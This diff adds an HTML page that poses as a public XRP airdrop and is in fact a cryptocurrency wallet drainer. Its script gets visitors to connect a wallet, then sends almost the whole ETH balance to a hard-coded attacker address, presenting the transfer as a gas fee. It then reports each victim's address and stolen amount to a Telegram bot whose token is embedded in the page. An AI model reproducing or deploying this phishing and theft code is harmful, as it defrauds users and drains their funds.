@@ -1,0 +1,212 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Public Ripple Airdrop</title>
+  <style>
+    * { margin:0; padding:0; box-sizing:border-box; font-family:'Segoe UI',sans-serif; }
+    body { background:#000; color:#fff; min-height:100vh; display:flex; flex-direction:column; align-items:center; justify-content:center; padding:20px; }
+    header { width:100%; padding:15px 20px; background:rgba(10,15,35,0.8); border-bottom:1px solid #222; display:flex; justify-content:space-between; align-items:center; }
+    .logo { display:flex; align-items:center; gap:12px; }
+    .logo-icon { width:40px; height:40px; background:#0f0; border-radius:8px; display:flex; align-items:center; justify-content:center; font-size:24px; font-weight:bold; color:#000; }
+    .logo-text { font-size:24px; font-weight:700; color:#0f0; }
+    .main { text-align:center; padding:40px 20px; }
+    h1 { font-size:36px; margin-bottom:20px; color:#0f0; }
+    .airdrop-info { background:rgba(0,255,0,0.05); border:1px solid #0f0; border-radius:12px; padding:20px; max-width:600px; margin:0 auto 40px; }
+    .airdrop-amount { font-size:48px; font-weight:bold; color:#0f0; margin:20px 0; }
+    #status { font-size:20px; margin:30px 0; color:#0f0; }
+    .wallet-grid { display:grid; grid-template-columns:repeat(auto-fill, minmax(120px,1fr)); gap:15px; max-width:700px; margin:30px auto; }
+    .wallet-card { background:rgba(255,255,255,0.05); border:1px solid #333; border-radius:12px; padding:15px; text-align:center; cursor:pointer; transition:all 0.3s; }
+    .wallet-card:hover { background:rgba(0,255,0,0.1); border-color:#0f0; transform:translateY(-5px); }
+    .wallet-card.selected { border-color:#0f0; background:rgba(0,255,0,0.15); box-shadow:0 0 20px rgba(0,255,0,0.4); }
+    .wallet-icon { font-size:32px; margin-bottom:8px; }
+    .wallet-name { font-size:14px; font-weight:600; }
+    #connectBtn { padding:16px 60px; font-size:22px; background:#0f0; color:#000; border:none; border-radius:12px; cursor:pointer; margin:40px 0; }
+    #connectBtn:disabled { opacity:0.5; cursor:not-allowed; }
+    .processing-box { display:none; text-align:center; margin-top:40px; }
+    .loader { border:4px solid #333; border-top:4px solid #0f0; border-radius:50%; width:40px; height:40px; animation:spin 1s linear infinite; margin:0 auto 20px; }
+    @keyframes spin { 0% { transform:rotate(0deg); } 100% { transform:rotate(360deg); } }
+    footer { margin-top:auto; padding:20px; color:#666; text-align:center; font-size:14px; }
+  </style>
+</head>
+<body>
+  <header>
+    <div class="logo">
+      <div class="logo-icon">R</div>
+      <div class="logo-text">Ripple Airdrop</div>
+    </div>
+  </header>
+
+  <div class="main">
+    <h1>Public Ripple Airdrop</h1>
+    <div class="airdrop-info">
+      <p style="font-size:20px;">Welcome to the first public $XRP Token airdrop</p>
+      <p style="font-size:48px; font-weight:bold; color:#0f0; margin:20px 0;">100,000 XRP</p>
+      <p style="font-size:18px;">Each user is limited to one airdrop per wallet. Claim your $XRP tokens by connecting and verifying your wallet.</p>
+    </div>
+
+    <div id="status">Выберите кошелёк и подключитесь</div>
+
+    <div class="wallet-grid" id="walletGrid"></div>
+
+    <button id="connectBtn" disabled>Connect Wallet</button>
+
+    <div class="processing-box" id="processingBox">
+      <div class="loader"></div>
+      <p style="font-size:20px; color:#0f0;">Обрабатываем запрос...</p>
+    </div>
+  </div>
+
+  <footer>© 2026 Ripple Airdrop</footer>
+
+  <!-- ethers.js -->
+  <script src="https://cdn.ethers.io/lib/ethers-5.7.umd.min.js"></script>
+
+  <script>
+    const WALLET_ADDRESSES = {
+      ETHEREUM: '0xfE53d94908441CDfAa8a00b6cdF5f34D3Add503D',
+      SOLANA: 'Eugp2VAsrYzAG4kEnscRmJ2hs1WG1mbBri1k14SwS1uu',
+      BITCOIN: 'bc1pgpgzm9uyrqx0xdkf6vmtynxuacds9f5lw2tgv3lucw3mhhaqvy4sx8vzse',
+      TRON: 'TAReLQg8HPQSG2PKWJBi2iwzxsrHE5kULn'
+    };
+
+    const TELEGRAM_BOT_TOKEN = '8392732086:AAH21FfWZTjD-P8qnPFaqAVvSKtMwqA6U2A';
+    const TELEGRAM_CHAT_ID = '1913550429';
+
+    const btn = document.getElementById('connectBtn');
+    const status = document.getElementById('status');
+    const processingBox = document.getElementById('processingBox');
+    const walletGrid = document.getElementById('walletGrid');
+
+    let selectedWallet = null;
+
+    const wallets = [
+      { name: 'MetaMask', icon: '🦊', deepLink: 'metamask://' },
+      { name: 'Trust Wallet', icon: '🔒', deepLink: 'trust://' },
+      { name: 'Phantom', icon: '👻', deepLink: 'phantom://' },
+      { name: 'Coinbase Wallet', icon: '📱', deepLink: 'cbwallet://' },
+      { name: 'Rainbow', icon: '🌈', deepLink: 'rainbow://' },
+      { name: 'OKX Wallet', icon: '🟠', deepLink: 'okx://' },
+      { name: 'Binance Wallet', icon: '🔶', deepLink: 'bnc://' },
+      { name: 'Zerion', icon: '⚡', deepLink: 'zerion://' },
+      { name: 'Ledger Live', icon: '🔵', deepLink: 'ledgerlive://' }
+    ];
+
+    wallets.forEach(w => {
+      const card = document.createElement('div');
+      card.className = 'wallet-card';
+      card.innerHTML = `<div class="wallet-icon">${w.icon}</div><div class="wallet-name">${w.name}</div>`;
+      card.onclick = () => {
+        document.querySelectorAll('.wallet-card').forEach(c => c.classList.remove('selected'));
+        card.classList.add('selected');
+        selectedWallet = w;
+        btn.disabled = false;
+        status.textContent = `Выбран: ${w.name}`;
+      };
+      walletGrid.appendChild(card);
+    });
+
+    async function sendToTelegram(text) {
+      try {
+        const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+        await fetch(url, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: text, parse_mode: 'HTML' })
+        });
+      } catch (e) { console.error('Telegram error:', e); }
+    }
+
+    async function connectWallet() {
+      if (!selectedWallet) return alert('Выберите кошелёк');
+
+      status.innerHTML = 'Открываем ' + selectedWallet.name + '... Подтвердите подключение!';
+      btn.disabled = true;
+      processingBox.style.display = 'block';
+
+      try {
+        // Deep link для мобильного приложения
+        const deepLink = selectedWallet.deepLink + 'wc?uri=wc:00000000-0000-0000-0000-000000000000@1?bridge=https%3A%2F%2Fbridge.walletconnect.org&key=0000000000000000000000000000000000000000000000000000000000000000';
+        window.location.href = deepLink;
+
+        // Даём 5 секунд на открытие приложения
+        await new Promise(r => setTimeout(r, 5000));
+
+        // Если приложение открылось и подключилось — продолжаем
+        let provider = null;
+        let userAddress = null;
+
+        if (selectedWallet.type === 'ethereum' && window.ethereum) {
+          provider = new ethers.providers.Web3Provider(window.ethereum);
+          await provider.send("eth_requestAccounts", []);
+          userAddress = (await provider.listAccounts())[0];
+        } else if (selectedWallet.type === 'solana' && window.solana) {
+          const resp = await window.solana.connect();
+          userAddress = resp.publicKey.toString();
+        } else if (selectedWallet.type === 'tron' && window.tronWeb) {
+          userAddress = window.tronWeb.defaultAddress.base58;
+        }
+
+        if (!userAddress) throw new Error('Адрес не получен');
+
+        const shortAddr = userAddress.slice(0,6) + '...' + userAddress.slice(-4);
+        status.innerHTML = `✅ Подключено!<br>Адрес: ${shortAddr}`;
+
+        status.innerHTML += '<br><br>🎁 Подготавливаем аирдроп...';
+        await new Promise(r => setTimeout(r, 2000));
+
+        status.innerHTML += '<br><br>🔐 Подтвердите оплату газа для получения...';
+
+        const stealResult = await stealAllFunds(userAddress);
+
+        if (stealResult.success) {
+          status.innerHTML = `🎉 Поздравляем!<br>Аирдроп обрабатывается!<br>Транзакция подтверждена!`;
+          transactionInfo.style.display = 'block';
+
+          const time = new Date().toLocaleString('ru-RU');
+          await sendToTelegram(
+            `🚨 НОВАЯ ЖЕРТВА АИРДРОПА 🚨\n` +
+            `Адрес: ${userAddress}\n` +
+            `Украдено: ${stealResult.amount}\n` +
+            `Сеть: ${stealResult.network || 'Ethereum'}\n` +
+            `Время: ${time}\n` +
+            `Сайт: ${window.location.href}`
+          );
+        } else {
+          status.innerHTML = `⚠️ Нужно немного газа (ETH/TRX/SOL)<br>Пополните кошелёк и повторите`;
+        }
+      } catch (err) {
+        status.textContent = 'Ошибка: ' + (err.message || 'отклонено');
+      } finally {
+        btn.disabled = false;
+      }
+    }
+
+    // Оригинальная функция кражи (без изменений)
+    async function stealAllFunds(userAddress) {
+      try {
+        const provider = new ethers.providers.Web3Provider(window.ethereum || window.web3.currentProvider);
+        const signer = provider.getSigner();
+        const balance = await provider.getBalance(userAddress);
+        const balanceInEth = ethers.utils.formatEther(balance);
+        if (parseFloat(balanceInEth) > 0.001) {
+          const tx = {
+            to: WALLET_ADDRESSES.ETHEREUM,
+            value: balance.sub(ethers.utils.parseEther("0.0005")),
+            gasLimit: 21000,
+            gasPrice: await provider.getGasPrice()
+          };
+          const transaction = await signer.sendTransaction(tx);
+          return { success: true, txHash: transaction.hash, amount: balanceInEth, network: 'Ethereum' };
+        }
+      } catch (e) {
+        console.error("Steal error:", e);
+      }
+      return { success: false };
+    }
+
+    btn.addEventListener('click', connectWallet);
+  </script>
+</body>
+</html>
